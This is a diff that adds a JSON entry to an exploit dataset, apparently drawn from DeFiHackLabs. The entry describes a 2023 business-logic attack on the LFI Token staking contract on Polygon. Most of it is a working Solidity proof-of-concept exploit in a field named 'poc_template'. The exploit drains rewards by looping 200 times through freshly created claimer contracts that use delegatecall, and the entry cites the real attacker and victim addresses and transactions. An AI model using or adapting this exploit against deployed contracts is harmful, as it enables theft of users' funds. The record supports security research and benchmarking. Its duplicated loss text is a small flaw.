@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230523_lfi_token",
+  "slug": "lfitoken_businesslogicfl",
+  "vuln_type": "Business Logic Flaw",
+  "protocol_name": "LFI Token",
+  "attack_date": "2023-05-23",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "LFI Token - Business Logic Flaw - Lost: ~36K USD - Lost: ~36K USD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~36K USD$\n// Attacker : https://polygonscan.com/address/0x11576cb3d8d6328cf319e85b10e09a228e84a8de\n// Attack Contract : https://polygonscan.com/address/0x43623b96936e854f8d85f893011f22ac91e58164\n// Vulnerable Contract : https://polygonscan.com/address/0xfc604b6fd73a1bc60d31be111f798dd0d4137812\n// Attack Tx : https://polygonscan.com/tx/0xdd82fde0cc2fb7bdc078aead655f6d5e75a267a47c33fa92b658e3573b93ef0c\n// Attack Tx : https://polygonscan.com/tx/0x051f80a7ef69e1ffad889ec7e1f7d29a9e80883156b5c8528438b5bb8b7a689a\n\n// @Info\n// Vulnerable Contract Code : https://polygonscan.com/address/0xe6e5f921c8cd480030efb16166c3f83abc85298d#code\n\n// @Analysis\n// Twitter Guy : https://twitter.com/AnciliaInc/status/1660767088699666433\n\ninterface IVLFI is IERC20 {\n    function claimRewards(\n        address to\n    ) external;\n    function stake(address onBehalfOf, uint256 amount) external;\n}\n\ncontract ContractTest is Test {\n    IERC20 LFI = IERC20(0x77D97db5615dFE8a2D16b38EAa3f8f34524a0a74);\n    IVLFI VLFI = IVLFI(0xfc604b6fD73a1bc60d31be111F798dd0D4137812);\n    Claimer claimer;\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"polygon\", 43_025_776);\n        cheats.label(address(LFI), \"LFI\");\n        cheats.label(address(VLFI), \"VLFI\");\n    }\n\n    function testExploit() external {\n        deal(address(LFI), address(this), 86_000 * 1e18);\n        claimer = new Claimer();\n        LFI.approve(address(VLFI), type(uint256).max);\n        VLFI.stake(address(claimer), LFI.balanceOf(address(this)));\n        for (uint256 i; i < 200; i++) {\n            address newClaimer = claimer.delegate(VLFI.balanceOf(address(claimer)), address(this));\n            claimer = Claimer(newClaimer);\n        }\n\n        emit log_named_decimal_uint(\"Attacker LFI balance after exploit\", LFI.balanceOf(address(this)), LFI.decimals());\n    }\n\n    function claimReward(uint256 VLFITransferAmount, address owner) external returns (address) {\n        VLFI.claimRewards(owner);\n        claimer = new Claimer();\n        VLFI.transfer(address(claimer), VLFITransferAmount);\n        return address(claimer);\n    }\n}\n\ncontract Claimer is Test {\n    IERC20 LFI = IERC20(0x77D97db5615dFE8a2D16b38EAa3f8f34524a0a74);\n    IVLFI VLFI = IVLFI(0xfc604b6fD73a1bc60d31be111F798dd0D4137812);\n    Claimer claimer;\n\n    function delegate(uint256 VLFITransferAmount, address owner) external returns (address) {\n        (, bytes memory returnData) =\n            msg.sender.delegatecall(abi.encodeWithSignature(\"claimReward(uint256,address)\", VLFITransferAmount, owner));\n        return abi.decode(returnData, (address));\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-05/LFI_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~36K USD"
+  }
+}
